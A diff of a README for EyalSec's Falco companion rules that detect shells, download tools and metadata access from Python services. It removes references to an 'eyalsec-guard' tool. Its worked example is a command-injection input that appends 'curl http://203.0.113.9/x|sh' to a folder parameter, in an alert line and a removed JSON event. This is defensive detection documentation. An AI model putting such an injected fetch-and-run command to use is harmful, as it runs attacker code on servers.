@@ -1,6 +1,6 @@
 # Falco companion rules for Python services
 
-[`eyalsec-python.rules.yaml`](eyalsec-python.rules.yaml) is a small [Falco](https://falco.org/) rule file, maintained by [EyalSec](https://eyalsec.com), that alerts when a Python service, AI agent or MCP server starts a shell, starts a download tool, or connects to the cloud metadata address. Falco sees the process-level effect of an attack. eyalsec-guard and es-python show the Python-level cause of the same moment. Used together, an alert comes with the line of code and the input behind it.
+[`eyalsec-python.rules.yaml`](eyalsec-python.rules.yaml) is a small [Falco](https://falco.org/) rule file, maintained by [EyalSec](https://eyalsec.com), that alerts when a Python service, AI agent or MCP server starts a shell, starts a download tool, or connects to the cloud metadata address. Falco sees the process-level effect of an attack. es-python shows the Python-level cause of the same moment. Used together, an alert comes with the line of code and the input behind it.
 
 Falco is a CNCF project for runtime security on Linux hosts, containers and Kubernetes. Thank you to its maintainers; everything here builds on their rule language and default rules.
 
@@ -37,24 +37,16 @@ Warning Shell spawned by Python process (shell=sh cmdline=sh -c du -s reports;cu
  parent=uvicorn parent_cmdline=uvicorn vulnerable_app:app grandparent=bash cwd=/srv/app user=app uid=1000 pid=4312 ppid=4188)
 ```
 
-**eyalsec-guard, inside the process** (`python -m eyalsec_guard -m uvicorn vulnerable_app:app`):
-
-```json
-{"category": "command", "event": "subprocess.Popen",
- "detail": "/bin/sh -c du -s reports;curl http://203.0.113.9/x|sh",
- "site": "/srv/app/vulnerable_app.py:25 in disk", "blocked": false}
-```
-
 **es-python, inside the process with the data flow** (`es-python -m uvicorn vulnerable_app:app`): the event in your dashboard shows the source (the `folder` query parameter of the request), the sink (the command) and the call path between them, and Raise mode stops the command before it starts.
 
-| | Falco | eyalsec-guard | es-python |
-|---|---|---|---|
-| Sees | Processes, connections and files of every workload on the host | Commands, `eval`/`exec`, pickle loads, connections and files of one Python process | The same operations, plus the untrusted data that reached them |
-| Names | Process, parent, user, container | The line of Python code and the stack | Source, sink and call path |
-| Can stop it | Alerts, and responds through Falco Talon or your own automation | Yes, `--block` raises at the line | Yes, Raise mode |
-| Runs | As a host or cluster agent | `pip install eyalsec-guard`, open source | Start the app with `es-python` in place of `python` |
+| | Falco | es-python |
+|---|---|---|
+| Sees | Processes, connections and files of every workload on the host | Commands, `eval`/`exec`, deserialization, queries, connections and file paths of the Python process, with the untrusted data that reached them |
+| Names | Process, parent, user, container | Source, sink, the line of Python code and the call path |
+| Can stop it | Alerts, and responds through Falco Talon or your own automation | Yes, with a Raise rule |
+| Runs | As a host or cluster agent | Start the app with `es-python` in place of `python` |
 
-A practical setup: Falco across the cluster for every workload, and es-python (or eyalsec-guard) in the Python services, so that a Falco alert on a Python pod can be opened next to the event that names the request and the line.
+A practical setup: Falco across the cluster for every workload, and es-python in the Python services, so that a Falco alert on a Python pod can be opened next to the event that names the request and the line.
 
 ## Run the same service under es-python
 
